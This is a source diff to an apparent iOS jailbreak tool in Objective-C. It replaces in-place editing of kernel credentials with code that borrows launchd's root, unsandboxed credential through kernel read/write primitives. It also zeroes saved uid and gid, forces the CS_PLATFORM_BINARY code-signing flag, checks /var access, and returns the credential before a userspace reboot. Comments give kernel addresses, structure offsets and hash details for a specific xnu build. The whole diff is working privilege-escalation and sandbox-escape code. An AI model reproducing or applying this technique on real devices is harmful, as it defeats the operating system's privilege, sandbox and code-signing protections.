@@ -64,80 +64,15 @@ typedef NS_ENUM(NSInteger, JBErrorCode) {
     JBErrorCodeFailedDuplicateApps           = -14,
 };
 
-// Credential hash bookkeeping.
-//
-// On xnu-13432 (iOS 27.2, 24B119) every ucred sits in kauth_cred_table, an
-// SMR hash keyed by the credential's content. kauth_cred_free
-// (0xfffffff00a6cbcd4) recomputes that hash and panics with "Unable to find
-// item ... @smr.c:2829" if the entry is not in the bucket it names. The hash
-// function (0xfffffff00a6ca868) is Jenkins one-at-a-time over:
-//   ucred + 0x18, 0x60 bytes   cr_posix (uid, ruid, svuid, groups, rgid,
-//                              svgid, gmuid, cr_flags at ucred + 0x74)
-//   ucred + 0x80, 0x10 bytes   cr_audit
-//   label + 0x08, 0x18 bytes   the three MAC policy slots, only when
-//                              cr_flags bit 1 (CRF_MAC_ENFORCE) is set
-// elevatePrivileges edits six posix fields and label slot 1 in place, so the
-// credential must hold its original bytes again before its last reference
-// drops. The snapshot below records them and the restore proves the hash is
-// back to its first value.
-#define LAB_CRED_POSIX_OFFSET 0x18
-#define LAB_CRED_POSIX_SIZE   0x60
-#define LAB_CRED_FLAGS_OFFSET 0x74
-#define LAB_CRED_LABEL_OFFSET 0x78
-#define LAB_CRED_AUDIT_OFFSET 0x80
-#define LAB_CRED_AUDIT_SIZE   0x10
-#define LAB_LABEL_SLOTS_OFFSET 0x08
-#define LAB_LABEL_SLOTS_SIZE   0x18
-
-typedef struct {
-    BOOL valid;
-    uint64_t ucred;
-    uint64_t label;
-    uint8_t posix[LAB_CRED_POSIX_SIZE];
-    uint8_t audit[LAB_CRED_AUDIT_SIZE];
-    uint8_t slots[LAB_LABEL_SLOTS_SIZE];
-    uint32_t hash;
-} LabCredSnapshot;
-
-static LabCredSnapshot gLabCredSnapshot;
+// iOS 17+ (xnu-13432 / iOS 27 in particular) hashes credential contents into
+// kauth_cred_table, so editing uid/gid or MAC label slots in place leaves the
+// credential in the wrong SMR bucket and panics when it is freed. On those
+// systems elevation borrows launchd's untouched credential for this process
+// and returns it before the process exits or forks anything long-lived.
+static BOOL gLabRootBorrowed;
+static uint64_t gLabOriginalUcred;
+static uint64_t gLabBorrowedUcred;
 extern char **environ;
-
-static uint32_t LabJenkinsUpdate(const uint8_t *bytes, size_t size, uint32_t hash)
-{
-    for (size_t i = 0; i < size; i++) {
-        hash += bytes[i];
-        hash += hash << 10;
-        hash ^= hash >> 6;
-    }
-    return hash;
-}
-
-static BOOL LabCredLayoutKnown(void)
-{
-    return koffsetof(ucred, uid) == LAB_CRED_POSIX_OFFSET &&
-        koffsetof(ucred, label) == LAB_CRED_LABEL_OFFSET;
-}
-
-static BOOL LabCredCapture(uint64_t ucred, LabCredSnapshot *out)
-{
-    memset(out, 0, sizeof(*out));
-    if (!ucred || !LabCredLayoutKnown()) return NO;
-    out->ucred = ucred;
-    out->label = kread_ptr(ucred + LAB_CRED_LABEL_OFFSET);
-    if (kreadbuf(ucred + LAB_CRED_POSIX_OFFSET, out->posix, sizeof(out->posix)) != 0 ||
-        kreadbuf(ucred + LAB_CRED_AUDIT_OFFSET, out->audit, sizeof(out->audit)) != 0) return NO;
-    if (out->label &&
-        kreadbuf(out->label + LAB_LABEL_SLOTS_OFFSET, out->slots, sizeof(out->slots)) != 0) return NO;
-    uint32_t hash = LabJenkinsUpdate(out->posix, sizeof(out->posix), 0);
-    hash = LabJenkinsUpdate(out->audit, sizeof(out->audit), hash);
-    uint8_t flags = out->posix[LAB_CRED_FLAGS_OFFSET - LAB_CRED_POSIX_OFFSET];
-    if ((flags & 2) && out->label) {
-        hash = LabJenkinsUpdate(out->slots, sizeof(out->slots), hash);
-    }
-    out->hash = hash;
-    out->valid = YES;
-    return YES;
-}
 
 @implementation DOJailbreaker
 
@@ -335,32 +270,113 @@ static BOOL LabCredCapture(uint64_t ucred, LabCredSnapshot *out)
     return nil;
 }
 
+- (NSError *)returnBorrowedRootCredential
+{
+    if (!gLabRootBorrowed) return nil;
+
+    uint64_t proc = proc_self();
+    pid_t pid = getpid();
+    uint64_t current = proc_ucred(proc);
+    int r = proc_ucred_return(pid, proc);
+    uint64_t after = proc_ucred(proc);
+    BOOL restored = (r == 0 && after == gLabOriginalUcred);
+
+    printf("CRED_RETURN pid=%d rc=%d current=%#llx after=%#llx original=%#llx borrowed=%#llx %s\n",
+           pid, r, current, after, gLabOriginalUcred, gLabBorrowedUcred,
+           restored ? "MATCH" : "MISMATCH");
+    [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:@"DIAG CRED_RETURN pid=%d rc=%d after=%#llx original=%#llx borrowed=%#llx %@",
+                                           pid, r, after, gLabOriginalUcred, gLabBorrowedUcred,
+                                           restored ? @"MATCH" : @"MISMATCH"] debug:YES];
+
+    if (!restored) {
+        [[DOUIManager sharedInstance] syncDurableLog];
+        return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey:[NSString stringWithFormat:@"Failed to return borrowed credential (rc=%d after=%#llx original=%#llx)", r, after, gLabOriginalUcred]}];
+    }
+
+    gLabRootBorrowed = NO;
+    gLabOriginalUcred = 0;
+    gLabBorrowedUcred = 0;
+    return nil;
+}
+
+- (NSError *)elevationErrorWithCode:(JBErrorCode)code message:(NSString *)message rollback:(BOOL)rollback
+{
+    if (rollback) {
+        NSError *rollbackError = [self returnBorrowedRootCredential];
+        if (rollbackError) {
+            [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:@"DIAG CRED_RETURN elevation rollback failed: %@", rollbackError.localizedDescription] debug:YES];
+        }
+    }
+    return [NSError errorWithDomain:JBErrorDomain code:code userInfo:@{NSLocalizedDescriptionKey:message}];
+}
+
 - (NSError *)elevatePrivileges
 {
     uint64_t proc = proc_self();
-    uint64_t ucred = proc_ucred(proc);
 
-    // Record the hashed bytes before the first in-place edit.
-    if (!gLabCredSnapshot.valid) {
-        if (LabCredCapture(ucred, &gLabCredSnapshot)) {
-            uint64_t slot1 = 0;
-            memcpy(&slot1, gLabCredSnapshot.slots + 8, sizeof(slot1));
-            printf("CRED_SNAPSHOT ucred=%#llx label=%#llx flags=%#x mac_enforce=%d slot1=%#llx hash=%#x\n",
-                   gLabCredSnapshot.ucred, gLabCredSnapshot.label,
-                   gLabCredSnapshot.posix[LAB_CRED_FLAGS_OFFSET - LAB_CRED_POSIX_OFFSET],
-                   (gLabCredSnapshot.posix[LAB_CRED_FLAGS_OFFSET - LAB_CRED_POSIX_OFFSET] & 2) != 0,
-                   slot1, gLabCredSnapshot.hash);
-            [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:@"DIAG CRED_SNAPSHOT ucred=%#llx label=%#llx flags=%#x slot1=%#llx hash=%#x",
-                                                   gLabCredSnapshot.ucred, gLabCredSnapshot.label,
-                                                   gLabCredSnapshot.posix[LAB_CRED_FLAGS_OFFSET - LAB_CRED_POSIX_OFFSET],
-                                                   slot1, gLabCredSnapshot.hash] debug:YES];
+    if (ucred_content_is_hashed()) {
+        // On hashed credentials only a counted pointer swap is allowed. Borrow
+        // launchd's untouched credential (uid 0, gid 0, no sandbox) instead of
+        // writing any hashed byte in place.
+        if (getuid() != 0 || getgid() != 0) {
+            if (gLabRootBorrowed) {
+                NSError *staleError = [self returnBorrowedRootCredential];
+                if (staleError) return staleError;
+            }
+
+            uint64_t launchdProc = proc_find(1);
+            uint64_t launchdUcred = launchdProc ? proc_ucred(launchdProc) : 0;
+            uint64_t original = 0;
+            int r = launchdUcred ? proc_ucred_borrow(getpid(), proc, launchdUcred, &original) : -1;
+            printf("CRED_BORROW pid=%d rc=%d launchd_proc=%#llx launchd_ucred=%#llx original=%#llx\n",
+                   getpid(), r, launchdProc, launchdUcred, original);
+            [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:@"DIAG CRED_BORROW pid=%d rc=%d launchd_ucred=%#llx original=%#llx",
+                                                   getpid(), r, launchdUcred, original] debug:YES];
+            if (r != 0 || !original || !launchdUcred) {
+                [[DOUIManager sharedInstance] syncDurableLog];
+                return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey:[NSString stringWithFormat:@"Failed to borrow launchd credential (rc=%d)", r]}];
+            }
+
+            gLabRootBorrowed = YES;
+            gLabOriginalUcred = original;
+            gLabBorrowedUcred = launchdUcred;
         }
-        else {
-            printf("CRED_SNAPSHOT unavailable ucred=%#llx layout_known=%d\n", ucred, LabCredLayoutKnown());
-            [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:@"DIAG CRED_SNAPSHOT unavailable ucred=%#llx layout_known=%d",
-                                                   ucred, LabCredLayoutKnown()] debug:YES];
+
+        // These proc fields are not part of the credential hash.
+        kwrite32(proc + koffsetof(proc, svuid), 0);
+        kwrite32(proc + koffsetof(proc, svgid), 0);
+
+        uid_t currentUid = getuid();
+        if (currentUid != 0) {
+            return [self elevationErrorWithCode:JBErrorCodeFailedGetRoot message:[NSString stringWithFormat:@"Failed to get root, uid still %d", currentUid] rollback:YES];
         }
+        gid_t currentGid = getgid();
+        if (currentGid != 0) {
+            return [self elevationErrorWithCode:JBErrorCodeFailedGetRoot message:[NSString stringWithFormat:@"Failed to get root, gid still %d", currentGid] rollback:YES];
+        }
+
+        // The borrowed launchd credential is unsandboxed; verify /var access.
+        NSError *error = nil;
+        [[NSFileManager defaultManager] contentsOfDirectoryAtPath:@"/var" error:&error];
+        if (error) {
+            return [self elevationErrorWithCode:JBErrorCodeFailedUnsandbox message:[NSString stringWithFormat:@"Failed to unsandbox, /var does not seem accessible (%s)", error.description.UTF8String] rollback:YES];
+        }
+        setenv("HOME", "/var/root", true);
+        setenv("CFFIXED_USER_HOME", "/var/root", true);
+        setenv("TMPDIR", "/var/tmp", true);
+
+        proc_csflags_set(proc, CS_PLATFORM_BINARY);
+        uint32_t csflags = 0;
+        csops(getpid(), CS_OPS_STATUS, &csflags, sizeof(csflags));
+        if (!(csflags & CS_PLATFORM_BINARY)) {
+            return [self elevationErrorWithCode:JBErrorCodeFailedPlatformize message:@"Failed to get CS_PLATFORM_BINARY" rollback:YES];
+        }
+
+        return nil;
     }
+
+    // Legacy path: credentials are not content-hashed, in-place edits are safe.
+    uint64_t ucred = proc_ucred(proc);
 
     // Get uid 0
     kwrite32(proc + koffsetof(proc, svuid), 0);
@@ -664,57 +680,11 @@ void *boomerang_server(struct boomerang_info *info)
 
 - (NSError *)cleanUpPostExploitation
 {
-    if (gLabCredSnapshot.valid) {
-        // Put back every hashed byte this app changed, on the credential it
-        // changed. Write only what differs, then prove the kernel's hash of
-        // the credential equals the value it was inserted with.
-        LabCredSnapshot *snap = &gLabCredSnapshot;
-        uint64_t current = proc_ucred(proc_self());
-        if (current != snap->ucred) {
-            printf("CRED_RESTORE note: proc credential changed %#llx -> %#llx, restoring the edited one\n",
-                   snap->ucred, current);
-        }
-        LabCredSnapshot now;
-        if (!LabCredCapture(snap->ucred, &now)) {
-            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey:@"Failed to read the credential for restore"}];
-        }
-        unsigned posixWrites = 0, slotWrites = 0;
-        for (size_t off = 0; off < LAB_CRED_POSIX_SIZE; off += 4) {
-            if (memcmp(now.posix + off, snap->posix + off, 4) != 0) {
-                uint32_t value = 0;
-                memcpy(&value, snap->posix + off, sizeof(value));
-                kwrite32(snap->ucred + LAB_CRED_POSIX_OFFSET + off, value);
-                posixWrites++;
-            }
-        }
-        if (snap->label && now.label == snap->label) {
-            for (size_t off = 0; off < LAB_LABEL_SLOTS_SIZE; off += 8) {
-                if (memcmp(now.slots + off, snap->slots + off, 8) != 0) {
-                    uint64_t value = 0;
-                    memcpy(&value, snap->slots + off, sizeof(value));
-                    kwrite64(snap->label + LAB_LABEL_SLOTS_OFFSET + off, value);
-                    slotWrites++;
-                }
-            }
-        }
-        LabCredSnapshot after;
-        BOOL read = LabCredCapture(snap->ucred, &after);
-        BOOL same = read && after.label == snap->label &&
-            memcmp(after.posix, snap->posix, sizeof(after.posix)) == 0 &&
-            memcmp(after.audit, snap->audit, sizeof(after.audit)) == 0 &&
-            memcmp(after.slots, snap->slots, sizeof(after.slots)) == 0 &&
-            after.hash == snap->hash;
-        printf("CRED_RESTORE ucred=%#llx posix_writes=%u slot_writes=%u hash_before_restore=%#x hash_after=%#x hash_original=%#x %s\n",
-               snap->ucred, posixWrites, slotWrites, now.hash, read ? after.hash : 0, snap->hash,
-               same ? "MATCH" : "MISMATCH");
-        [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:@"DIAG CRED_RESTORE ucred=%#llx posix_writes=%u slot_writes=%u hash_before=%#x hash_after=%#x hash_original=%#x %@",
-                                               snap->ucred, posixWrites, slotWrites, now.hash, read ? after.hash : 0, snap->hash,
-                                               same ? @"MATCH" : @"MISMATCH"] debug:YES];
-        if (!same) {
-            [[DOUIManager sharedInstance] syncDurableLog];
-            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedGetRoot userInfo:@{NSLocalizedDescriptionKey:@"Credential hash did not return to its original value"}];
-        }
-        return nil;
+    if (ucred_content_is_hashed()) {
+        // The credential itself was never edited, so returning the borrowed
+        // pointer restores the original credential and leaves every hashed
+        // byte exactly as the kernel inserted it.
+        return [self returnBorrowedRootCredential];
     }
 
     if (@available(iOS 17.0, *)) {
@@ -903,8 +873,8 @@ void *boomerang_server(struct boomerang_info *info)
     [[DOUIManager sharedInstance] sendLog:DOLocalizedString(@"Rebooting Userspace") debug:NO];
     [[DOUIManager sharedInstance] sendLog:@"DIAG finalize begin" debug:YES];
     [[DOUIManager sharedInstance] syncDurableLog];
-    if (!gLabCredSnapshot.valid) {
-        [[DOUIManager sharedInstance] sendLog:@"DIAG finalize no credential snapshot; legacy reboot path" debug:YES];
+    if (!ucred_content_is_hashed()) {
+        [[DOUIManager sharedInstance] sendLog:@"DIAG finalize non-hashed credential; legacy reboot path" debug:YES];
         [[DOUIManager sharedInstance] copyBaseBinDiagnostics];
         [[DOUIManager sharedInstance] syncDurableLog];
         [[DOEnvironmentManager sharedManager] rebootUserspace];
@@ -915,10 +885,12 @@ void *boomerang_server(struct boomerang_info *info)
     // label, and the server decides from the caller's audit token. This
     // kernel no longer keeps that token where the server patches it
     // (proc_ro.task_tokens is 0 from 26.5 on), so the request is refused and
-    // jbctl is never started. Instead: raise this process's own credential
-    // again, start jbctl parked on a pipe, put every hashed credential byte
-    // back, and only then let jbctl reboot userspace. jbctl gets its own
-    // credential at exec, so nothing edited in place is ever freed.
+    // jbctl is never started. Instead: borrow launchd's untouched credential
+    // for this process again, start jbctl parked on a pipe, return the
+    // borrowed credential so this process is back on its own untouched
+    // credential, and only then let jbctl reboot userspace. jbctl already has
+    // its own process credential from fork, so returning the parent's borrow
+    // does not affect it.
     NSError *error = [self elevatePrivileges];
     if (error) {
         printf("FINALIZE elevate failed: %s\n", error.description.UTF8String);
